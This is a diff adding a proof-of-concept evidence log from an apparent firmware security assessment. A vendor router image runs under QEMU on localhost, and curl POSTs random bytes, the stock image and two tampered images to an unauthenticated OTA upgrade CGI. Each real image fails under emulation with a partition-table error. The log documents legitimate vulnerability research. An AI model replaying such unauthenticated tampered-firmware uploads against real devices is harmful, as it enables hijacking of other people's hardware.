@@ -1,0 +1,51 @@
+# B15-01 full-system QEMU, vendor rootfs, maintenance-key branch (postdetect=1). Host: 127.0.0.1 only.
+$ qemu-system-arm ...   (full argv in poc/evidence/l1_fullsystem_run1/argv.txt)
+   -name B15-01-run1 -M virt,highmem=off -cpu cortex-a15 -m 512 -no-reboot -display none -monitor none -serial stdio -kernel ~/datasets/kernels/arm_virt/ ...
+vm pid 1618848   rcS completed after 9.507 s   tcp/8080 reachable from the host: True
+# guest serial console (inittab shell) before the requests:
+tcp        0      0 0.0.0.0:8080            0.0.0.0:*               LISTEN      116/httpd
+ls: /etc/httpd.conf: No such file or directory
+ls: /webroot/httpd.conf: No such file or directory
+ls: /webroot/.htpasswd: No such file or directory
+# curl lines below omit only the bookkeeping options -m/-o/-D/-w and the scratch directory prefix
+# (full argv of every request: poc/evidence/l1_fullsystem_run1/<name>.curl.txt). No Cookie/Authorization header is sent.
+# --- GET /cgi-bin/webconfig?page=upgrade (maintenance status/upgrade page), no credentials
+$ curl -sS 'http://127.0.0.1:56149/cgi-bin/webconfig?page=upgrade'
+HTTP/1.0 200 OK
+    ... (5563-byte HTML upgrade page; real line from the body:)
+    <form id="upgradeForm" name="upgradeForm" enctype="multipart/form-data" action="/cgi-bin/ota-upgrade-cgi?page=upgrade&action=submit" method="post">
+curl: http_code=200  bytes=5563  seconds=0.071438
+# --- POST 256 random bytes
+$ curl -sS -H Expect: -F 'filename=@t1_garbage.bin;type=application/octet-stream' 'http://127.0.0.1:56149/cgi-bin/ota-upgrade-cgi?page=upgrade&action=submit'
+HTTP/1.1 200 OK
+basePacketHeaderCheck the file magic error!
+guest console> OTA started (upgrade) from 192.168.1.2 (null)
+guest console> OTA Error: packetheader error, upgrade faild!
+curl: http_code=200  bytes=44  seconds=0.029462
+# --- POST vendor image (sha256 85a77416...c92d)
+$ curl -sS -H Expect: -F 'filename=@t2_orig.z;type=application/octet-stream' 'http://127.0.0.1:56149/cgi-bin/ota-upgrade-cgi?page=upgrade&action=submit'
+HTTP/1.1 200 OK
+get_partition_table: parse env error
+cant get partition tables
+guest console> OTA started (upgrade) from 192.168.1.2 (null)
+guest console> OTA Error: error to open: /proc/nand_flash_id
+guest console> OTA Error: Software Upgrade Failed - cannot read partition table...
+curl: http_code=200  bytes=63  seconds=6.988307
+# --- POST attacker-modified image, CRC32 fields left as shipped
+$ curl -sS -H Expect: -F 'filename=@t3_tampered_stale_crc.z;type=application/octet-stream' 'http://127.0.0.1:56149/cgi-bin/ota-upgrade-cgi?page=upgrade&action=submit'
+HTTP/1.1 200 OK
+get_partition_table: parse env error
+cant get partition tables
+guest console> OTA started (upgrade) from 192.168.1.2 (null)
+guest console> OTA Error: error to open: /proc/nand_flash_id
+guest console> OTA Error: Software Upgrade Failed - cannot read partition table...
+curl: http_code=200  bytes=63  seconds=7.182091
+# --- POST attacker-modified image, CRC32 fields recomputed
+$ curl -sS -H Expect: -F 'filename=@t4_tampered_restamped.z;type=application/octet-stream' 'http://127.0.0.1:56149/cgi-bin/ota-upgrade-cgi?page=upgrade&action=submit'
+HTTP/1.1 200 OK
+get_partition_table: parse env error
+cant get partition tables
+guest console> OTA started (upgrade) from 192.168.1.2 (null)
+guest console> OTA Error: error to open: /proc/nand_flash_id
+guest console> OTA Error: Software Upgrade Failed - cannot read partition table...
+curl: http_code=200  bytes=63  seconds=6.993710
